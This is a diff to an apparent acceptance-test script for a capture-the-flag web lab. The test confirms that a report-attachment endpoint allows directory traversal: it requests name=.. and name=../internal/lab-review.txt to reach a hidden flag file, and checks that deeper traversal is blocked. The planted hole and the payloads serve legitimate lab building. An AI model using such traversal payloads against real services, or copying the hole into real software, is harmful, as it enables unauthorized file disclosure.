@@ -5,6 +5,8 @@
 证据写入脚本同目录的 accept_evidence_clinic/。
 """
 
+from html import unescape
+
 import glob
 import json
 import os
@@ -269,18 +271,52 @@ def main():
         own_report = 7000 + a_id * 10 + 1
         report_page = team.get(clinic("/reports/%d" % own_report, a_id))
         check("报告详情页列出附件链接", "report-sample.txt" in report_page.text)
-        default = team.get(clinic("/reports/%d/attachment" % own_report, a_id))
-        check("附件接口正常返回样例附件", default.status_code == 200 and "report-sample.txt" in default.text)
+        detail_links = [unescape(href) for href in
+                        re.findall(r'href="([^"]*attachment[^"]*)"', report_page.text)]
+        detail_link = next((href for href in detail_links if "name=report-sample.txt" in href), "")
+        check("详情页附件链接带文件名参数 name=report-sample.txt", bool(detail_link), detail_links)
+        default = team.get(BASE + detail_link) if detail_link else team.get(
+            clinic("/reports/%d/attachment" % own_report, a_id))
+        check("点击详情页附件得到样例附件",
+              default.status_code == 200 and "report-sample.txt" in default.text,
+              default.status_code)
         check("样例附件本身不含 Flag", fa["report_file_leak"] not in default.text)
         parent = team.get(clinic("/reports/%d/attachment?name=.." % own_report, a_id))
         check("附件路径可向上浏览目录", parent.status_code == 200 and "internal" in parent.text,
               parent.status_code)
-        leak = team.get(clinic("/reports/%d/attachment?name=../internal/lab-review.txt" % own_report, a_id))
-        check("向上浏览读到内部复核说明（第四枚 Flag）",
-              leak.status_code == 200 and fa["report_file_leak"] in leak.text, leak.status_code)
+        parent_links = [unescape(href) for href in
+                        re.findall(r'href="([^"]*attachment[^"]*)"', parent.text)]
+        attachments_link = next((href for href in parent_links
+                                 if "name=" in href and "attachments" in href), "")
+        back = team.get(BASE + attachments_link) if attachments_link else None
+        check("目录列表里点 attachments 能回到附件目录",
+              back is not None and back.status_code == 200
+              and "report-sample.txt" in back.text,
+              None if back is None else back.status_code)
+        internal_link = next((href for href in parent_links
+                              if "name=" in href and "internal" in href), "")
+        internal_page = team.get(BASE + internal_link) if internal_link else None
+        check("目录列表里点 internal 能进入内部目录",
+              internal_page is not None and internal_page.status_code == 200
+              and "lab-review.txt" in internal_page.text,
+              None if internal_page is None else internal_page.status_code)
+        review_links = [unescape(href) for href in
+                        re.findall(r'href="([^"]*attachment[^"]*)"',
+                                   internal_page.text if internal_page is not None else "")]
+        review_link = next((href for href in review_links if "lab-review" in href), "")
+        leak = team.get(BASE + review_link) if review_link else None
+        check("目录列表里点开内部复核说明即得第四枚 Flag",
+              leak is not None and leak.status_code == 200
+              and fa["report_file_leak"] in leak.text,
+              None if leak is None else leak.status_code)
+        direct = team.get(clinic("/reports/%d/attachment?name=../internal/lab-review.txt"
+                                 % own_report, a_id))
+        check("也可以直接把 name 改成 ../internal/lab-review.txt",
+              direct.status_code == 200 and fa["report_file_leak"] in direct.text,
+              direct.status_code)
         outside = team.get(clinic("/reports/%d/attachment?name=../../../../runtime" % own_report, a_id))
         check("附件接口无法越出实例媒体目录", outside.status_code == 404, outside.status_code)
-        save("07_attachment_leak.txt", leak.text)
+        save("07_attachment_leak.txt", leak.text if leak is not None else "")
 
         chat = requests.post(BASE + "/ai-provider/v1/chat/completions",
                              headers={"Authorization": "Bearer %s" % key},
